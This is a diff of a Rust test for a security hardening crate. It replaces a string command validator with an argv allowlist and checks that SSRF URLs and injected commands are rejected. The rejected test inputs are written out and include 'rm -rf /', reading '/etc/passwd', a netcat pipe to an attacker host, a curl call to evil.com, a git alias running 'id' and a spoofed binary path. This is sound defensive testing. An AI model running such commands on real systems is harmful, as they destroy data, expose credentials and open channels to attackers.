@@ -16,7 +16,7 @@ use capbolt::admission::{AdmissionError, MAX_FRAME_BYTES, admit_frame, uniform_d
 use capbolt::audit::verify_audit_log;
 use capbolt::clients::{McpClient, unwrap_client_config, wrap_client_config};
 use capbolt::hardening::{
-    validate_command, validate_path_jail, validate_sql_read_only, validate_ssrf_url,
+    validate_command_argv, validate_path_jail, validate_sql_read_only, validate_ssrf_url,
 };
 use capbolt::hitl::HitlError;
 use capbolt::lockfile::Lockfile;
@@ -290,13 +290,21 @@ fn t07_layer3_ssrf_and_command_guards() {
     assert!(validate_ssrf_url("http://docs.example.com/plain", &allowed_domains).is_err());
     assert!(validate_ssrf_url("https://evil.example.org/exfil", &allowed_domains).is_err());
 
-    let allowed_bins = vec!["ls".to_string(), "git".to_string()];
-    assert!(validate_command("ls -la", &allowed_bins).is_ok());
-    assert!(validate_command("ls -la; rm -rf /", &allowed_bins).is_err());
-    assert!(validate_command("ls && cat /etc/passwd", &allowed_bins).is_err());
-    assert!(validate_command("ls | nc attacker 4444", &allowed_bins).is_err());
-    assert!(validate_command("git status $(whoami)", &allowed_bins).is_err());
-    assert!(validate_command("curl https://evil.com", &allowed_bins).is_err());
+    let allowed_argv = vec![
+        vec!["ls".to_string(), "-la".to_string()],
+        vec!["git".to_string(), "status".to_string()],
+    ];
+    let s = |xs: &[&str]| xs.iter().map(|x| (*x).to_string()).collect::<Vec<_>>();
+    assert!(validate_command_argv(&s(&["ls", "-la"]), &allowed_argv).is_ok());
+    assert!(validate_command_argv(&s(&["git", "status"]), &allowed_argv).is_ok());
+    assert!(validate_command_argv(&s(&["ls", "&", "id"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["ls", "-la;", "rm", "-rf", "/"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["ls", "-la", "/etc"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["git", "-c", "alias.x=!id", "x"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["cat", "/etc/passwd"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["/tmp/evil/git", "status"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["/usr/bin/ls", "-la"]), &allowed_argv).is_err());
+    assert!(validate_command_argv(&s(&["curl", "https://evil.com"]), &allowed_argv).is_err());
 }
 
 #[test]
